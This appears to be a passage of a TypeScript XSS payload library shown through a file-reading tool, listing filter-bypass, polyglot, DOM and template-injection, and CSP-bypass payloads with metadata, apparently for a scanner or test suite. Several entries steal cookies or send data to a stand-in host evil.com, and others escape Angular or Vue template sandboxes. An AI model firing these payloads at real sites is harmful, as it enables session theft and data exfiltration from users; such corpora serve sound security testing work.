+  1424→  1424→    severity: 'high',
+  1425→  1425→    bypassTechnique: 'decimal-entity',
+  1426→  1426→    requiresInteraction: false,
+  1427→  1427→    cspBypass: false,
+  1428→  1428→    obfuscationLevel: 1
+  1429→  1429→  },
+  1430→  1430→  {
+  1431→  1431→    id: 'BYP-011',
+  1432→  1432→    payload: '&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;',
+  1433→  1433→    category: 'filter-bypass',
+  1434→  1434→    context: ['html-body'],
+  1435→  1435→    browser: ['all'],
+  1436→  1436→    description: 'Hex entity encoded brackets',
+  1437→  1437→    severity: 'high',
+  1438→  1438→    bypassTechnique: 'hex-entity',
+  1439→  1439→    requiresInteraction: false,
+  1440→  1440→    cspBypass: false,
+  1441→  1441→    obfuscationLevel: 1
+  1442→  1442→  },
+  1443→  1443→  {
+  1444→  1444→    id: 'BYP-012',
+  1445→  1445→    payload: '<img src=x onerror="&#97;&#108;&#101;&#114;&#116;(1)">',
+  1446→  1446→    category: 'filter-bypass',
+  1447→  1447→    context: ['html-body'],
+  1448→  1448→    browser: ['all'],
+  1449→  1449→    description: 'Entity encoded alert in attribute',
+  1450→  1450→    severity: 'critical',
+  1451→  1451→    bypassTechnique: 'decimal-entity',
+  1452→  1452→    requiresInteraction: false,
+  1453→  1453→    cspBypass: false,
+  1454→  1454→    obfuscationLevel: 1
+  1455→  1455→  },
+  1456→  1456→  {
+  1457→  1457→    id: 'BYP-013',
+  1458→  1458→    payload: '<!--[if gte IE 4]><script>alert(1)</script><![endif]-->',
+  1459→  1459→    category: 'filter-bypass',
+  1460→  1460→    context: ['html-body'],
+  1461→  1461→    browser: ['IE'],
+  1462→  1462→    description: 'IE conditional comment',
+  1463→  1463→    severity: 'high',
+  1464→  1464→    bypassTechnique: 'ie-conditional',
+  1465→  1465→    requiresInteraction: false,
+  1466→  1466→    cspBypass: false,
+  1467→  1467→    obfuscationLevel: 2
+  1468→  1468→  },
+  1469→  1469→  {
+  1470→  1470→    id: 'BYP-014',
+  1471→  1471→    payload: '<![CDATA[<]]>script<![CDATA[>]]>alert(1)<![CDATA[<]]>/script<![CDATA[>]]>',
+  1472→  1472→    category: 'filter-bypass',
+  1473→  1473→    context: ['html-body'],
+  1474→  1474→    browser: ['quirks-mode'],
+  1475→  1475→    description: 'CDATA section abuse',
+  1476→  1476→    severity: 'high',
+  1477→  1477→    bypassTechnique: 'cdata-abuse',
+  1478→  1478→    requiresInteraction: false,
+  1479→  1479→    cspBypass: false,
+  1480→  1480→    obfuscationLevel: 3
+  1481→  1481→  },
+  1482→  1482→  {
+  1483→  1483→    id: 'BYP-015',
+  1484→  1484→    payload: '<img src=1 onerror=\u0061lert(1)>',
+  1485→  1485→    category: 'filter-bypass',
+  1486→  1486→    context: ['html-body'],
+  1487→  1487→    browser: ['all'],
+  1488→  1488→    description: 'Unicode escape in attribute',
+  1489→  1489→    severity: 'critical',
+  1490→  1490→    bypassTechnique: 'unicode-escape',
+  1491→  1491→    requiresInteraction: false,
+  1492→  1492→    cspBypass: false,
+  1493→  1493→    obfuscationLevel: 2
+  1494→  1494→  },
+  1495→  1495→  {
+  1496→  1496→    id: 'BYP-016',
+  1497→  1497→    payload: '<img src=x onerror=a&#108;ert(1)>',
+  1498→  1498→    category: 'filter-bypass',
+  1499→  1499→    context: ['html-body'],
+  1500→  1500→    browser: ['all'],
+  1501→  1501→    description: 'Partial entity encoding in attr',
+  1502→  1502→    severity: 'critical',
+  1503→  1503→    bypassTechnique: 'partial-entity',
+  1504→  1504→    requiresInteraction: false,
+  1505→  1505→    cspBypass: false,
+  1506→  1506→    obfuscationLevel: 1
+  1507→  1507→  },
+  1508→  1508→  {
+  1509→  1509→    id: 'BYP-017',
+  1510→  1510→    payload: '<script>\\u0061lert(1)</script>',
+  1511→  1511→    category: 'filter-bypass',
+  1512→  1512→    context: ['script-block'],
+  1513→  1513→    browser: ['all'],
+  1514→  1514→    description: 'Unicode escape sequence in JS',
+  1515→  1515→    severity: 'critical',
+  1516→  1516→    bypassTechnique: 'js-unicode',
+  1517→  1517→    requiresInteraction: false,
+  1518→  1518→    cspBypass: false,
+  1519→  1519→    obfuscationLevel: 1
+  1520→  1520→  },
+  1521→  1521→  {
+  1522→  1522→    id: 'BYP-018',
+  1523→  1523→    payload: '<script>\\x61lert(1)</script>',
+  1524→  1524→    category: 'filter-bypass',
+  1525→  1525→    context: ['script-block'],
+  1526→  1526→    browser: ['all'],
+  1527→  1527→    description: 'Hex escape sequence in JS',
+  1528→  1528→    severity: 'critical',
+  1529→  1529→    bypassTechnique: 'js-hex-escape',
+  1530→  1530→    requiresInteraction: false,
+  1531→  1531→    cspBypass: false,
+  1532→  1532→    obfuscationLevel: 1
+  1533→  1533→  },
+  1534→  1534→  {
+  1535→  1535→    id: 'BYP-019',
+  1536→  1536→    payload: '<script>alert(1)</script style="display:none"',
+  1537→  1537→    category: 'filter-bypass',
+  1538→  1538→    context: ['html-body'],
+  1539→  1539→    browser: ['some-parsers'],
+  1540→  1540→    description: 'Extra attribute to confuse filter',
+  1541→  1541→    severity: 'high',
+  1542→  1542→    bypassTechnique: 'extra-attributes',
+  1543→  1543→    requiresInteraction: false,
+  1544→  1544→    cspBypass: false,
+  1545→  1545→    obfuscationLevel: 1
+  1546→  1546→  },
+  1547→  1547→  {
+  1548→  1548→    id: 'BYP-020',
+  1549→  1549→    payload: '<script/xss>alert(1)</script>',
+  1550→  1550→    category: 'filter-bypass',
+  1551→  1551→    context: ['html-body'],
+  1552→  1552→    browser: ['IE', 'Safari'],
+  1553→  1553→    description: 'Slash in script tag name',
+  1554→  1554→    severity: 'critical',
+  1555→  1555→    bypassTechnique: 'tag-modification',
+  1556→  1556→    requiresInteraction: false,
+  1557→  1557→    cspBypass: false,
+  1558→  1558→    obfuscationLevel: 1
+  1559→  1559→  },
+  1560→  1560→
+  1561→  1561→  // ==========================================================================
+  1562→  1562→  // POLYGLOT PAYLOADS (work in multiple contexts)
+  1563→  1563→  // ==========================================================================
+  1564→  1564→  {
+  1565→  1565→    id: 'POL-001',
+  1566→  1566→    payload: '"\'><script>alert(1)</script>',
+  1567→  1567→    category: 'polyglot',
+  1568→  1568→    context: ['html-attribute', 'html-body'],
+  1569→  1569→    browser: ['all'],
+  1570→  1570→    description: 'Quote + tag breakout polyglot',
+  1571→  1571→    severity: 'critical',
+  1572→  1572→    bypassTechnique: 'polyglot',
+  1573→  1573→    requiresInteraction: false,
+  1574→  1574→    cspBypass: false,
+  1575→  1575→    obfuscationLevel: 0
+  1576→  1576→  },
+  1577→  1577→  {
+  1578→  1578→    id: 'POL-002',
+  1579→  1579→    payload: '\'"><script>alert(document.cookie)</script>',
+  1580→  1580→    category: 'polyglot',
+  1581→  1581→    context: ['html-attribute', 'html-body'],
+  1582→  1582→    browser: ['all'],
+  1583→  1583→    description: 'Polyglot with cookie theft',
+  1584→  1584→    severity: 'critical',
+  1585→  1585→    bypassTechnique: 'polyglot',
+  1586→  1586→    requiresInteraction: false,
+  1587→  1587→    cspBypass: false,
+  1588→  1588→    obfuscationLevel: 0
+  1589→  1589→  },
+  1590→  1590→  {
+  1591→  1591→    id: 'POL-003',
+  1592→  1592→    payload: '\'"><img src=x onerror=alert(1)>',
+  1593→  1593→    category: 'polyglot',
+  1594→  1594→    context: ['html-attribute', 'html-body'],
+  1595→  1595→    browser: ['all'],
+  1596→  1596→    description: 'Polyglot with img handler',
+  1597→  1597→    severity: 'critical',
+  1598→  1598→    bypassTechnique: 'polyglot',
+  1599→  1599→    requiresInteraction: false,
+  1600→  1600→    cspBypass: false,
+  1601→  1601→    obfuscationLevel: 0
+  1602→  1602→  },
+  1603→  1603→  {
+  1604→  1604→    id: 'POL-004',
+  1605→  1605→    payload: '\'"><svg/onload=alert(1)>',
+  1606→  1606→    category: 'polyglot',
+  1607→  1607→    context: ['html-attribute', 'html-body'],
+  1608→  1608→    browser: ['all'],
+  1609→  1609→    description: 'Polyglot with svg handler',
+  1610→  1610→    severity: 'critical',
+  1611→  1611→    bypassTechnique: 'polyglot',
+  1612→  1612→    requiresInteraction: false,
+  1613→  1613→    cspBypass: false,
+  1614→  1614→    obfuscationLevel: 0
+  1615→  1615→  },
+  1616→  1616→  {
+  1617→  1617→    id: 'POL-005',
+  1618→  1618→    payload: '\'"><body/onload=alert(1)>',
+  1619→  1619→    category: 'polyglot',
+  1620→  1620→    context: ['html-attribute', 'html-body'],
+  1621→  1621→    browser: ['all'],
+  1622→  1622→    description: 'Polyglot with body handler',
+  1623→  1623→    severity: 'critical',
+  1624→  1624→    bypassTechnique: 'polyglot',
+  1625→  1625→    requiresInteraction: false,
+  1626→  1626→    cspBypass: false,
+  1627→  1627→    obfuscationLevel: 0
+  1628→  1628→  },
+  1629→  1629→  {
+  1630→  1630→    id: 'POL-006',
+  1631→  1631→    payload: '\'"><details/open/ontoggle=alert(1)>',
+  1632→  1632→    category: 'polyglot',
+  1633→  1633→    context: ['html-attribute', 'html-body'],
+  1634→  1634→    browser: ['Chrome', 'Edge'],
+  1635→  1635→    description: 'Polyglot with auto-firing details',
+  1636→  1636→    severity: 'critical',
+  1637→  1637→    bypassTechnique: 'polyglot',
+  1638→  1638→    requiresInteraction: false,
+  1639→  1639→    cspBypass: false,
+  1640→  1640→    obfuscationLevel: 0
+  1641→  1641→  },
+  1642→  1642→  {
+  1643→  1643→    id: 'POL-007',
+  1644→  1644→    payload: 'javascript:alert(1)//\'"-->></script></title></textarea><script>alert(1)</script>',
+  1645→  1645→    category: 'polyglot',
+  1646→  1646→    context: ['href-src', 'script-block', 'html-body'],
+  1647→  1647→    browser: ['all'],
+  1648→  1648→    description: 'Universal polyglot payload',
+  1649→  1649→    severity: 'critical',
+  1650→  1650→    bypassTechnique: 'polyglot',
+  1651→  1651→    requiresInteraction: true,
+  1652→  1652→    cspBypass: true,
+  1653→  1653→    obfuscationLevel: 2
+  1654→  1654→  },
+  1655→  1655→  {
+  1656→  1656→    id: 'POL-008',
+  1657→  1657→    payload: '\'-alert(1)-\'',
+  1658→  1658→    category: 'polyglot',
+  1659→  1659→    context: ['javascript', 'script-block'],
+  1660→  1660→    browser: ['all'],
+  1661→  1661→    description: 'JS string context polyglot',
+  1662→  1662→    severity: 'high',
+  1663→  1663→    bypassTechnique: 'polyglot',
+  1664→  1664→    requiresInteraction: false,
+  1665→  1665→    cspBypass: false,
+  1666→  1666→    obfuscationLevel: 0
+  1667→  1667→  },
+  1668→  1668→  {
+  1669→  1669→    id: 'POL-009',
+  1670→  1670→    payload: '"-alert(1)-"',
+  1671→  1671→    category: 'polyglot',
+  1672→  1672→    context: ['javascript', 'script-block'],
+  1673→  1673→    browser: ['all'],
+  1674→  1674→    description: 'Double-quote JS polyglot',
+  1675→  1675→    severity: 'high',
+  1676→  1676→    bypassTechnique: 'polyglot',
+  1677→  1677→    requiresInteraction: false,
+  1678→  1678→    cspBypass: false,
+  1679→  1679→    obfuscationLevel: 0
+  1680→  1680→  },
+  1681→  1681→  {
+  1682→  1682→    id: 'POL-010',
+  1683→  1683→    payload: '\\"-alert(1)//',
+  1684→  1684→    category: 'polyglot',
+  1685→  1685→    context: ['javascript', 'script-block', 'json'],
+  1686→  1686→    browser: ['all'],
+  1687→  1687→    description: 'JS/JSON compatible polyglot',
+  1688→  1688→    severity: 'high',
+  1689→  1689→    bypassTechnique: 'polyglot',
+  1690→  1690→    requiresInteraction: false,
+  1691→  1691→    cspBypass: false,
+  1692→  1692→    obfuscationLevel: 1
+  1693→  1693→  },
+  1694→  1694→  {
+  1695→  1695→    id: 'POL-011',
+  1696→  1696→    payload: '</script><script>alert(1)</script>',
+  1697→  1697→    category: 'polyglot',
+  1698→  1698→    context: ['script-block', 'html-body'],
+  1699→  1699→    browser: ['all'],
+  1700→  1700→    description: 'Close and reopen script tag',
+  1701→  1701→    severity: 'critical',
+  1702→  1702→    bypassTechnique: 'tag-close-reopen',
+  1703→  1703→    requiresInteraction: false,
+  1704→  1704→    cspBypass: false,
+  1705→  1705→    obfuscationLevel: 0
+  1706→  1706→  },
+  1707→  1707→  {
+  1708→  1708→    id: 'POL-012',
+  1709→  1709→    payload: '</title><script>alert(1)</script>',
+  1710→  1710→    category: 'polyglot',
+  1711→  1711→    context: ['html-body'],
+  1712→  1712→    browser: ['all'],
+  1713→  1713→    description: 'Title close breakout',
+  1714→  1714→    severity: 'critical',
+  1715→  1715→    bypassTechnique: 'tag-close-reopen',
+  1716→  1716→    requiresInteraction: false,
+  1717→  1717→    cspBypass: false,
+  1718→  1718→    obfuscationLevel: 0
+  1719→  1719→  },
+  1720→  1720→  {
+  1721→  1721→    id: 'POL-013',
+  1722→  1722→    payload: '</textarea><script>alert(1)</script>',
+  1723→  1723→    category: 'polyglot',
+  1724→  1724→    context: ['html-body'],
+  1725→  1725→    browser: ['all'],
+  1726→  1726→    description: 'Textarea close breakout',
+  1727→  1727→    severity: 'critical',
+  1728→  1728→    bypassTechnique: 'tag-close-reopen',
+  1729→  1729→    requiresInteraction: false,
+  1730→  1730→    cspBypass: false,
+  1731→  1731→    obfuscationLevel: 0
+  1732→  1732→  },
+  1733→  1733→  {
+  1734→  1734→    id: 'POL-014',
+  1735→  1735→    payload: '--!><script>alert(1)</script>',
+  1736→  1736→    category: 'polyglot',
+  1737→  1737→    context: ['html-body', 'inner-html'],
+  1738→  1738→    browser: ['all'],
+  1739→  1739→    description: 'Comment close breakout',
+  1740→  1740→    severity: 'critical',
+  1741→  1741→    bypassTechnique: 'comment-close',
+  1742→  1742→    requiresInteraction: false,
+  1743→  1743→    cspBypass: false,
+  1744→  1744→    obfuscationLevel: 0
+  1745→  1745→  },
+  1746→  1746→
+  1747→  1747→  // ==========================================================================
+  1748→  1748→  // DOM-BASED XSS INDICATORS
+  1749→  1749→  // ==========================================================================
+  1750→  1750→  {
+  1751→  1751→    id: 'DOM-001',
+  1752→  1752→    payload: '#<img src=1 onerror=alert(1)>',
+  1753→  1753→    category: 'dom-based',
+  1754→  1754→    context: ['url'],
+  1755→  1755→    browser: ['all'],
+  1756→  1756→    description: 'Fragment injection for hash-based DOM XSS',
+  1757→  1757→    severity: 'high',
+  1758→  1758→    bypassTechnique: 'fragment-injection',
+  1759→  1759→    requiresInteraction: false,
+  1760→  1760→    cspBypass: false,
+  1761→  1761→    obfuscationLevel: 0
+  1762→  1762→  },
+  1763→  1763→  {
+  1764→  1764→    id: 'DOM-002',
+  1765→  1765→    payload: '#javascript:alert(1)',
+  1766→  1766→    category: 'dom-based',
+  1767→  1767→    context: ['url'],
+  1768→  1768→    browser: ['all'],
+  1769→  1769→    description: 'JavaScript URI in fragment',
+  1770→  1770→    severity: 'high',
+  1771→  1771→    bypassTechnique: 'fragment-javascript',
+  1772→  1772→    requiresInteraction: true,
+  1773→  1773→    cspBypass: true,
+  1774→  1774→    obfuscationLevel: 0
+  1775→  1775→  },
+  1776→  1776→  {
+  1777→  1777→    id: 'DOM-003',
+  1778→  1778→    payload: '#1\'-alert(1)-\'',
+  1779→  1779→    category: 'dom-based',
+  1780→  1780→    context: ['url'],
+  1781→  1781→    browser: ['all'],
+  1782→  1782→    description: 'Fragment breaking JS string context',
+  1783→  1783→    severity: 'high',
+  1784→  1784→    bypassTechnique: 'fragment-string-break',
+  1785→  1785→    requiresInteraction: false,
+  1786→  1786→    cspBypass: false,
+  1787→  1787→    obfuscationLevel: 0
+  1788→  1788→  },
+  1789→  1789→  {
+  1790→  1790→    id: 'DOM-004',
+  1791→  1791→    payload: '{{constructor.constructor("alert(1)")()}}',
+  1792→  1792→    category: 'dom-based',
+  1793→  1793→    context: ['template'],
+  1794→  1794→    browser: ['Angular-legacy'],
+  1795→  1795→    description: 'Angular template injection',
+  1796→  1796→    severity: 'critical',
+  1797→  1797→    bypassTechnique: 'angular-sandbox-escape',
+  1798→  1798→    requiresInteraction: false,
+  1799→  1799→    cspBypass: false,
+  1800→  1800→    obfuscationLevel: 2
+  1801→  1801→  },
+  1802→  1802→  {
+  1803→  1803→    id: 'DOM-005',
+  1804→  1804→    payload: '${alert(1)}',
+  1805→  1805→    category: 'dom-based',
+  1806→  1806→    context: ['template'],
+  1807→  1807→    browser: ['template-engines'],
+  1808→  1808→    description: 'Template literal injection',
+  1809→  1809→    severity: 'high',
+  1810→  1810→    bypassTechnique: 'template-injection',
+  1811→  1811→    requiresInteraction: false,
+  1812→  1812→    cspBypass: false,
+  1813→  1813→    obfuscationLevel: 0
+  1814→  1814→  },
+  1815→  1815→  {
+  1816→  1816→    id: 'DOM-006',
+  1817→  1817→    payload: '<%= alert(1) %>',
+  1818→  1818→    category: 'dom-based',
+  1819→  1819→    context: ['template'],
+  1820→  1820→    browser: ['ERB', 'EJS'],
+  1821→  1821→    description: 'ERB/EJS template injection',
+  1822→  1822→    severity: 'critical',
+  1823→  1823→    bypassTechnique: 'server-template',
+  1824→  1824→    requiresInteraction: false,
+  1825→  1825→    cspBypass: false,
+  1826→  1826→    obfuscationLevel: 0
+  1827→  1827→  },
+  1828→  1828→  {
+  1829→  1829→    id: 'DOM-007',
+  1830→  1830→    payload: '{{_constructor.constructor("alert(1)")()}}',
+  1831→  1831→    category: 'dom-based',
+  1832→  1832→    context: ['template'],
+  1833→  1833→    browser: ['Vue-legacy'],
+  1834→  1834→    description: 'Vue template injection variant',
+  1835→  1835→    severity: 'critical',
+  1836→  1836→    bypassTechnique: 'vue-sandbox-escape',
+  1837→  1837→    requiresInteraction: false,
+  1838→  1838→    cspBypass: false,
+  1839→  1839→    obfuscationLevel: 2
+  1840→  1840→  },
+  1841→  1841→
+  1842→  1842→  // ==========================================================================
+  1843→  1843→  // CSP BYPASS ATTEMPTS
+  1844→  1844→  // ==========================================================================
+  1845→  1845→  {
+  1846→  1846→    id: 'CSP-001',
+  1847→  1847→    payload: '<script src=https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js></script>',
+  1848→  1848→    category: 'csp-bypass',
+  1849→  1849→    context: ['html-body'],
+  1850→  1850→    browser: ['all'],
+  1851→  1851→    description: 'Load trusted CDN library',
+  1852→  1852→    severity: 'medium',
+  1853→  1853→    bypassTechnique: 'trusted-cdn',
+  1854→  1854→    requiresInteraction: false,
+  1855→  1855→    cspBypass: true,
+  1856→  1856→    obfuscationLevel: 0
+  1857→  1857→  },
+  1858→  1858→  {
+  1859→  1859→    id: 'CSP-002',
+  1860→  1860→    payload: '<link rel="stylesheet" href="https://evil.com/style.css">',
+  1861→  1861→    category: 'csp-bypass',
+  1862→  1862→    context: ['html-body'],
+  1863→  1863→    browser: ['all'],
+  1864→  1864→    description: 'CSS import for data exfiltration',
+  1865→  1865→    severity: 'medium',
+  1866→  1866→    bypassTechnique: 'css-import',
+  1867→  1867→    requiresInteraction: false,
+  1868→  1868→    cspBypass: true,
+  1869→  1869→    obfuscationLevel: 0
+  1870→  1870→  },
+  1871→  1871→  {
+  1872→  1872→    id: 'CSP-003',
+  1873→  1873→    payload: '<meta http-equiv="refresh" content="0;url=javascript:alert(1)">',
+  1874→  1874→    category: 'csp-bypass',
+  1875→  1875→    context: ['html-body'],
+  1876→  1876→    browser: ['IE', 'old-browsers'],
+  1877→  1877→    description: 'Meta refresh with javascript URI',
+  1878→  1878→    severity: 'high',
+  1879→  1879→    bypassTechnique: 'meta-refresh',
+  1880→  1880→    requiresInteraction: false,
+  1881→  1881→    cspBypass: true,
+  1882→  1882→    obfuscationLevel: 1
+  1883→  1883→  },
+  1884→  1884→  {
+  1885→  1885→    id: 'CSP-004',
+  1886→  1886→    payload: '<object data="javascript:alert(1)">',
+  1887→  1887→    category: 'csp-bypass',
+  1888→  1888→    context: ['html-body'],
+  1889→  1889→    browser: ['IE', 'Firefox-old'],
+  1890→  1890→    description: 'Object tag javascript URI',
+  1891→  1891→    severity: 'high',
+  1892→  1892→    bypassTechnique: 'object-data',
+  1893→  1893→    requiresInteraction: false,
+  1894→  1894→    cspBypass: true,
+  1895→  1895→    obfuscationLevel: 1
+  1896→  1896→  },
+  1897→  1897→  {
+  1898→  1898→    id: 'CSP-005',
+  1899→  1899→    payload: '<embed src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">',
+  1900→  1900→    category: 'csp-bypass',
+  1901→  1901→    context: ['html-body'],
+  1902→  1902→    browser: ['Firefox'],
+  1903→  1903→    description: 'Embed with base64 data URI',
+  1904→  1904→    severity: 'high',
+  1905→  1905→    bypassTechnique: 'embed-data',
+  1906→  1906→    requiresInteraction: false,
+  1907→  1907→    cspBypass: true,
+  1908→  1908→    obfuscationLevel: 1
+  1909→  1909→  },
+  1910→  1910→  {
+  1911→  1911→    id: 'CSP-006',
+  1912→  1912→    payload: '<iframe srcdoc="<script>alert(1)</script>">',
+  1913→  1913→    category: 'csp-bypass',
+  1914→  1914→    context: ['html-body'],
+  1915→  1915→    browser: ['all'],
+  1916→  1916→    description: 'iframe srcdoc bypasses some CSP',
+  1917→  1917→    severity: 'high',
+  1918→  1918→    bypassTechnique: 'iframe-srcdoc',
+  1919→  1919→    requiresInteraction: false,
+  1920→  1920→    cspBypass: true,
+  1921→  1921→    obfuscationLevel: 1
+  1922→  1922→  },
+  1923→  1923→  {
+  1924→  1924→    id: 'CSP-007',
+  1925→  1925→    payload: '<a href="https://evil.com/?cookie=\'+document.cookie+\'">click</a>',
+  1926→  1926→    category: 'csp-bypass',
+  1927→  1927→    context: ['html-body', 'inner-html'],
+  1928→  1928→    browser: ['all'],
+  1929→  1929→    description: 'Data exfiltration via link',
+  1930→  1930→    severity: 'medium',
+  1931→  1931→    bypassTechnique: 'data-exfil',
+  1932→  1932→    requiresInteraction: true,
+  1933→  1933→    cspBypass: false,
+  1934→  1934→    obfuscationLevel: 0
+  1935→  1935→  },
+  1936→  1936→  {
+  1937→  1937→    id: 'CSP-008',
+  1938→  1938→    payload: '<form action="https://evil.com/collect"><input name=data><input type=submit></form>',
+  1939→  1939→    category: 'csp-bypass',
+  1940→  1940→    context: ['html-body', 'inner-html'],
+  1941→  1941→    browser: ['all'],
+  1942→  1942→    description: 'Form-based data collection',
+  1943→  1943→    severity: 'medium',
+  1944→  1944→    bypassTechnique: 'form-exfil',
+  1945→  1945→    requiresInteraction: true,
+  1946→  1946→    cspBypass: false,
+  1947→  1947→    obfuscationLevel: 0
+  1948→  1948→  },
+  1949→  1949→  {
+  1950→  1950→    id: 'CSP-009',
+  1951→  1951→    payload: '<script nonce="RANDOM_NONCE">alert(1)</script>',
+  1952→  1952→    category: 'csp-bypass',
+  1953→  1953→    context: ['html-body'],
+  1954→  1954→    browser: ['all'],
+  1955→  1955→    description: 'Nonce guessing attempt',
+  1956→  1956→    severity: 'low',
+  1957→  1957→    bypassTechnique: 'nonce-guessing',
+  1958→  1958→    requiresInteraction: false,
+  1959→  1959→    cspBypass: true,
+  1960→  1960→    obfuscationLevel: 2
+  1961→  1961→  },
+  1962→  1962→  {
+  1963→  1963→    id: 'CSP-010',
+  1964→  1964→    payload: '<base href="//evil.com/">',
+  1965→  1965→    category: 'csp-bypass',
+  1966→  1966→    context: ['html-body'],
+  1967→  1967→    browser: ['all'],
+  1968→  1968→    description: 'Base tag URL rewriting',
+  1969→  1969→    severity: 'high',
+  1970→  1970→    bypassTechnique: 'base-tag',
+  1971→  1971→    requiresInteraction: false,
+  1972→  1972→    cspBypass: false,
+  1973→  1973→    obfuscationLevel: 1
+  1974→  1974→  }
+  1975→  1975→];
+  1976→  1976→
+  1977→  1977→/**
+  1978→  1978→ * Generate additional payloads to reach 1000+
+  1979→  1979→ */
+  1980→  1980→function generateAdditionalPayloads(): XssPayload[] {
+  1981→  1981→  const additional: XssPayload[] = [];
+  1982→  1982→  let idCounter = 200;
+  1983→  1983→
+  1984→  1984→  // Generate more event handler variations
+  1985→  1985→  const events = [
+  1986→  1986→    'onload', 'onerror', 'onclick', 'onmouseover', 'onfocus', 'onblur',
+  1987→  1987→    'onsubmit', 'onreset', 'onchange', 'oninput', 'onkeydown', 'onkeyup',
+  1988→  1988→    'onkeypress', 'ontouchstart', 'ontouchend', 'ontouchmove', 'ondrag',
+  1989→  1989→    'ondragend', 'ondragenter', 'ondragleave', 'ondragover', 'ondrop',
+  1990→  1990→    'onscroll', 'onresize', 'onunload', 'onbeforeunload', 'onabort',
+  1991→  1991→    'oncanplay', 'oncanplaythrough', 'ondurationchange', 'onemptied',
+  1992→  1992→    'onended', 'onloadeddata', 'onloadedmetadata', 'onpause', 'onplay',
+  1993→  1993→    'onplaying', 'onprogress', 'onratechange', 'onseeked', 'onseeking',
+  1994→  1994→    'onstalled', 'onsuspend', 'ontimeupdate', 'onvolumechange', 'onwaiting',
+  1995→  1995→    'oncopy', 'oncut', 'onpaste', 'oncontextmenu', 'onwheel', 'onanimationstart',
+  1996→  1996→    'onanimationend', 'onanimationiteration', 'ontransitionend', 'onmessage',
+  1997→  1997→    'onoffline', 'ononline', 'onpopstate', 'onstorage', 'ontoggle',
+  1998→  1998→    'onpointerdown', 'onpointerup', 'onpointermove', 'onpointerenter',
+  1999→  1999→    'onpointerleave', 'onpointerover', 'onpointerout', 'onpointercancel',
+  2000→  2000→    'ongotpointercapture', 'onlostpointercapture'
+
+[showing lines 1-2000 of 2002; use offset=2001 with limit to continue reading]
